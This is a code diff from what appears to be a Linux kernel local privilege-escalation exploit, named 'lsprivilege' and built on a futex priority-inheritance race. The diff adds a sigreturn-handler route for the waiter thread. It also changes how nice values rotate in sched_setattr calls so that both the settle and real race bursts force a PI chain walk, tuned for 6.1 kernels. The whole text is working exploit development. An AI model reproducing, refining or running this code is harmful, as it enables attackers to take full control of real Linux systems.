@@ -21,6 +21,12 @@ namespace lsprivilege::race {
         support::disable_rseq_for_thread();
         int32_t tid = static_cast<int32_t>(syscall(SYS_gettid));
         race->waiter_tid.store(tid);
+        if (session::g_exploit_session.profile.route() ==
+            profile::RouteKind::SigreturnWaiter) {
+            const bool installed = route::install_sigreturn_handler();
+            pr_info("sigreturn handler waiter tid=%d install=%d\n", tid,
+                    installed ? 1 : 0);
+        }
         if (support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0) != 0)
             pr_error("waiter lock chain errno=%d\n", errno);
         race->waiter_ready.store(1);
@@ -123,13 +129,17 @@ namespace lsprivilege::race {
                     if (race->consumer_stop.load() ||
                         race->consumer_go.load() != seq)
                         break;
-                    race->consumer_calls.fetch_add(1);
                     race->consumer_inflight.store(1);
+                    race->consumer_calls.fetch_add(1);
                     errno = 0;
                     /* rotate the nice every call; (calls%19)+1 is what makes
-                 * sched_setattr succeed on 6.1 compact */
+                 * sched_setattr succeed on 6.1 compact. The sigreturn route
+                 * adds an offset so the settle and real bursts use different
+                 * nice values, forcing a PI walk on both. */
+                    const int32_t nice_offset =
+                            race->consumer_nice_offset.load(std::memory_order_relaxed);
                     int32_t consumer_nice = session::g_exploit_session.profile.has_compact_waiter()
-                                            ? (calls_this_seq % 19) + 1
+                                            ? ((calls_this_seq + nice_offset) % 19) + 1
                                             : kernel::PSELECT_CONSUMER_NICE;
                     long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
                     if (sched_ret != 0) {
